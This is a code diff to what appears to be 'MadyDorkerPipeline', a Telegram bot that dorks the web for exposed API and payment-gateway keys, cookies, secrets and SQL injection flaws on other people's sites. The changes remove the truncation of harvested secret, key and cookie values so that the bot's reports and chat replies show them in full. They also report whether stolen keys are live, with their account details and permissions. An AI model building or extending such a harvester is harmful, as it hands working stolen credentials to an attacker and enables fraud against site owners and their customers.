@@ -3229,7 +3229,7 @@ class MadyDorkerPipeline:
                                             "is_live": v.is_live,
                                             "confidence": v.confidence,
                                             "risk_level": v.risk_level,
-                                            "display_key": v.display_key,
+                                            "display_key": v.key_value,
                                         }
                                         for v in batch.results
                                     ]
@@ -3241,7 +3241,7 @@ class MadyDorkerPipeline:
                                                     fed = self.mady_feeder.feed_gateway(
                                                         url,
                                                         v.key_type,
-                                                        v.display_key,
+                                                        v.key_value,
                                                         extra={
                                                             "is_live": True,
                                                             "risk": v.risk_level,
@@ -4760,7 +4760,7 @@ class MadyDorkerPipeline:
             lines.append("--- SECRETS ---")
             for s in self.found_secrets:
                 stype = s.get("type", "unknown")
-                value = s.get("value", "")[:80]
+                value = s.get("value", "")
                 source = s.get("url", s.get("source", "N/A"))
                 lines.append(f"  [{stype}] {value}")
                 lines.append(f"    Source: {source}")
@@ -4789,7 +4789,7 @@ class MadyDorkerPipeline:
             if b3_cookies:
                 lines.append("--- B3 COOKIES ---")
                 for bc in b3_cookies:
-                    lines.append(f"  {bc.get('name', '?')}={bc.get('value', '?')[:60]}")
+                    lines.append(f"  {bc.get('name', '?')}={bc.get('value', '?')}")
                     lines.append(f"    Domain: {bc.get('domain', '?')}")
                 lines.append("")
         except Exception as e:
@@ -4812,7 +4812,7 @@ class MadyDorkerPipeline:
                         ctype = c.get("cookie_type", "")
                         tag = f" ({ctype})" if ctype else ""
                         lines.append(
-                            f"    {c.get('cookie_name', '?')}={c.get('cookie_value', '?')[:60]}{tag}"
+                            f"    {c.get('cookie_name', '?')}={c.get('cookie_value', '?')}{tag}"
                         )
                     lines.append("")
                 lines.append("")
@@ -4923,7 +4923,7 @@ class MadyDorkerPipeline:
                             s.get("url", ""),
                             s.get("type", ""),
                             "",
-                            s.get("value", "")[:80],
+                            s.get("value", ""),
                             s.get("time", ""),
                         ]
                     )
@@ -5468,7 +5468,7 @@ async def cmd_cookies(update: Update, context: ContextTypes.DEFAULT_TYPE):
         if b3_cookies:
             text += f"🔵 <b>B3 Distributed Tracing ({len(b3_cookies)}):</b>\n"
             for entry in b3_cookies[:20]:
-                text += f"  <b>{entry.get('name', '?')}</b>: <code>{entry.get('value', '?')[:60]}</code>\n"
+                text += f"  <b>{entry.get('name', '?')}</b>: <code>{entry.get('value', '?')}</code>\n"
                 text += f"  📍 {entry.get('url', '?')[:50]}\n\n"
         else:
             text += "🔵 B3 Cookies: None found yet\n\n"
@@ -5501,7 +5501,7 @@ async def cmd_cookies(update: Update, context: ContextTypes.DEFAULT_TYPE):
                         tag = " 🔑"
                     elif ctype == "b3":
                         tag = " 🔵"
-                    text += f"  <code>{name}={value[:50]}</code>{tag}\n"
+                    text += f"  <code>{name}={value}</code>{tag}\n"
                 if len(cookies) > 10:
                     text += f"  ... +{len(cookies) - 10} more\n"
                 text += "\n"
@@ -5522,7 +5522,7 @@ async def cmd_cookies(update: Update, context: ContextTypes.DEFAULT_TYPE):
             for url, cookies in list(b3_mem.items())[:10]:
                 text += f"  📍 {url[:50]}\n"
                 for name, value in cookies.items():
-                    text += f"    {name}: <code>{value[:40]}</code>\n"
+                    text += f"    {name}: <code>{value}</code>\n"
 
     # Cookie Hunter stats
     if hasattr(p, "cookie_hunter") and p.cookie_hunter:
@@ -5686,9 +5686,11 @@ async def cmd_sqlistats(update: Update, context: ContextTypes.DEFAULT_TYPE):
         text += "No SQLi vulnerabilities found yet."
 
     if len(text) > 4000:
-        text = text[:3990] + "\n\n<i>... truncated</i>"
-
-    await update.message.reply_text(text, parse_mode="HTML")
+        parts = [text[i : i + 4000] for i in range(0, len(text), 4000)]
+        for part in parts:
+            await update.message.reply_text(part, parse_mode="HTML")
+    else:
+        await update.message.reply_text(text, parse_mode="HTML")
 
 
 async def cmd_secrets(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -5709,8 +5711,8 @@ async def cmd_secrets(update: Update, context: ContextTypes.DEFAULT_TYPE):
         for gw in db_gateways[:15]:
             text += (
                 f"  <b>{gw.get('key_type', gw.get('type', '?'))}</b>\n"
-                f"  <code>{gw.get('key_value', gw.get('value', '?'))[:60]}</code>\n"
-                f"  📍 {gw.get('url', '?')[:50]}\n\n"
+                f"  <code>{gw.get('key_value', gw.get('value', '?'))}</code>\n"
+                f"  📍 {gw.get('url', '?')}\n\n"
             )
 
     if db_secrets:
@@ -5718,18 +5720,20 @@ async def cmd_secrets(update: Update, context: ContextTypes.DEFAULT_TYPE):
         for sec in db_secrets[:10]:
             text += (
                 f"  <b>{sec.get('secret_type', sec.get('type', '?'))}</b>\n"
-                f"  <code>{sec.get('value', '?')[:60]}</code>\n"
-                f"  📍 {sec.get('url', '?')[:50]}\n\n"
+                f"  <code>{sec.get('value', '?')}</code>\n"
+                f"  📍 {sec.get('url', '?')}\n\n"
             )
 
     if not db_gateways and not db_secrets:
         text += "No secrets found yet. Start pipeline with /dorkon"
 
-    # Truncate for Telegram 4096 char limit
+    # Split for Telegram 4096 char limit (send multiple messages)
     if len(text) > 4000:
-        text = text[:3990] + "\n\n<i>... truncated</i>"
-
-    await update.message.reply_text(text, parse_mode="HTML")
+        parts = [text[i : i + 4000] for i in range(0, len(text), 4000)]
+        for part in parts:
+            await update.message.reply_text(part, parse_mode="HTML")
+    else:
+        await update.message.reply_text(text, parse_mode="HTML")
 
 
 async def cmd_dumps(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -6058,7 +6062,7 @@ async def _do_scan(update: Update, url: str):
                 if js_analysis_result.secrets:
                     spa_msg += f"  🔑 Secrets in JS: <b>{len(js_analysis_result.secrets)}</b>\n"
                     for s in js_analysis_result.secrets[:3]:
-                        spa_msg += f"    [{s.secret_type}] {s.value[:40]}...\n"
+                        spa_msg += f"    [{s.secret_type}] {s.value}\n"
                 if js_analysis_result.page_routes:
                     spa_msg += (
                         f"  📍 Routes: <b>{len(js_analysis_result.page_routes)}</b>\n"
@@ -8508,7 +8512,7 @@ async def cmd_skvalidate(update: Update, context: ContextTypes.DEFAULT_TYPE):
             perms = ", ".join(result.permissions) if result.permissions else "unknown"
             await update.message.reply_text(
                 f"✅ <b>Key is LIVE!</b>\n"
-                f"Key: <code>{result.display_key}</code>\n"
+                f"Key: <code>{result.key_value}</code>\n"
                 f"Confidence: {result.confidence:.0%}\n\n"
                 f"<b>Account Info:</b>\n<code>{acct_lines}</code>\n\n"
                 f"<b>Permissions:</b> {perms}",
@@ -8517,7 +8521,7 @@ async def cmd_skvalidate(update: Update, context: ContextTypes.DEFAULT_TYPE):
         else:
             err = result.error or "Key is dead/invalid"
             await update.message.reply_text(
-                f"❌ <b>Key is DEAD</b>\nKey: <code>{key[:25]}...</code>\nError: {err}",
+                f"❌ <b>Key is DEAD</b>\nKey: <code>{key}</code>\nError: {err}",
                 parse_mode="HTML",
             )
     except Exception as e:
@@ -8635,7 +8639,7 @@ async def cmd_checkkey(update: Update, context: ContextTypes.DEFAULT_TYPE):
                 f"✅ <b>KEY IS LIVE!</b> ✅\n\n"
                 f"<b>Type:</b> {key_type}\n"
                 f"<b>Risk:</b> {risk_emoji} {result.risk_level}\n"
-                f"<b>Key:</b> <code>{result.display_key}</code>\n"
+                f"<b>Key:</b> <code>{result.key_value}</code>\n"
                 f"<b>Confidence:</b> {result.confidence:.0%}\n\n"
                 f"<b>Account Info:</b>\n{acct_lines}\n\n"
                 f"<b>Permissions:</b> {perms}"
